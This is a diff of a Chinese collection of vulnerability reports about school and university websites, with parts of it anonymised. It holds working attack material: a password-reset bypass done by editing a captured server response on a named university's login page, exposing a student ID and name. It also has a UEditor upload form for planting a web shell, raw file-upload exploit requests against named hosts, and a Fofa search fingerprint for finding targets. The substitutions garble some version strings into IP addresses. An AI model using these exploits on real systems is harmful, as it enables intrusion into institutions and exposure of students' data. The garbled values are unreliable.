@@ -27,7 +27,7 @@
 
 ### 华南农业大学 _ 教育行业漏洞报告平台
 
-网址：https://scau.mycospxk.com/index.html?v=2.40.1.1#/user/login   找回密码地址：https://scau.mycospxk.com/index.html?v=2.40.1.1#/user/forget-password 打开找回密码地址 测试账号 201920110418 罗晓滨 先抓包然后点击下一步 修改返回包 现在的返回包为：  {"Value":{"IsSuccess":true,"Message":"验证通 过","FieldName":"","Tel":"","Email":"291****<EMAIL-REDACTED>"},"R
+网址：https://scau.mycospxk.com/index.html?v=198.51.100.1#/user/login   找回密码地址：https://scau.mycospxk.com/index.html?v=198.51.100.1#/user/forget-password 打开找回密码地址 测试账号 201920110418 罗晓滨 先抓包然后点击下一步 修改返回包 现在的返回包为：  {"Value":{"IsSuccess":true,"Message":"验证通 过","FieldName":"","Tel":"","Email":"291****274@qq.com"},"R
 
 ### 文件上传html嵌套xss语句
 
@@ -71,7 +71,7 @@ Fofa：app=”联达 OA”    Poc：  上传文件：  POST /Hosp_Portal/uploadL
 
 ### 四川铁道职业学院
 
-UEDITOR 文件上传漏洞      <form  action="http://223.85.242.50:8083//ueditor/net/Controller.ashx ?action=catchimage&encod e=utf-8" enctype="application/x-www-form-urlencoded" method ="POST">  <p>shell addr:<input type="text" name="source[]" /></p >  <input type="submit" value="Submit" />  </form>      http
+UEDITOR 文件上传漏洞      <form  action="http://198.51.100.50:8083//ueditor/net/Controller.ashx ?action=catchimage&encod e=utf-8" enctype="application/x-www-form-urlencoded" method ="POST">  <p>shell addr:<input type="text" name="source[]" /></p >  <input type="submit" value="Submit" />  </form>      http
 
 ### 湘潭医卫职业技术学院 get shell 教育漏洞报告平台 (1)
 
@@ -79,7 +79,7 @@ UEDITOR 文件上传漏洞      <form  action="http://223.85.242.50:8083//uedito
 
 ### 华南农业大学 _ 教育行业漏洞报告平台 (1)
 
-网址：https://scau.mycospxk.com/index.html?v=2.40.1.1#/user/login   找回密码地址：https://scau.mycospxk.com/index.html?v=2.40.1.1#/user/forget-password 打开找回密码地址 测试账号 201920110418 罗晓滨 先抓包然后点击下一步 修改返回包 现在的返回包为：  {"Value":{"IsSuccess":true,"Message":"验证通 过","FieldName":"","Tel":"","Email":"291****<EMAIL-REDACTED>"},"R
+网址：https://scau.mycospxk.com/index.html?v=198.51.100.1#/user/login   找回密码地址：https://scau.mycospxk.com/index.html?v=198.51.100.1#/user/forget-password 打开找回密码地址 测试账号 201920110418 罗晓滨 先抓包然后点击下一步 修改返回包 现在的返回包为：  {"Value":{"IsSuccess":true,"Message":"验证通 过","FieldName":"","Tel":"","Email":"291****274@qq.com"},"R
 
 ### 清华大学 教育漏洞报告平台 (1)
 
@@ -130,7 +130,7 @@ Content-Type: multipart/form-data; boundary=A9-oH6XdEkeyrNu4cNSk-ppZB059oDDT
 POST /ajaxinvoke/frameworkModuleJob.processApkUpload.upload HTTP/1.1 
 Host: fxry.yyhq365.cn 
 User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_ 7) AppleWebKit/537.36 (KHTML, like 
-Gecko) Chrome/94.0.0.0 Safari/537.36 
+Gecko) Chrome/198.51.100.0 Safari/537.36 
 Accept-Encoding: gzip, deflate 
 Accept: */* 
 Connection: close 
@@ -160,7 +160,7 @@ tttest
 --00content0boundary00-- 
 访问文
 POST /Hosp_Portal/uploadLogo.aspx HTTP/1.1 
-Host: 39.164.72.92:38080   
+Host: 198.51.100.92:38080   
 User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_ 5) AppleWebKit/537.36 (KHTML, like 
 Gecko) Chrome/76.0.3809.132 Safari/537.36 
 Content-Type: multipart/form-data; boundary=00content0boundary00 
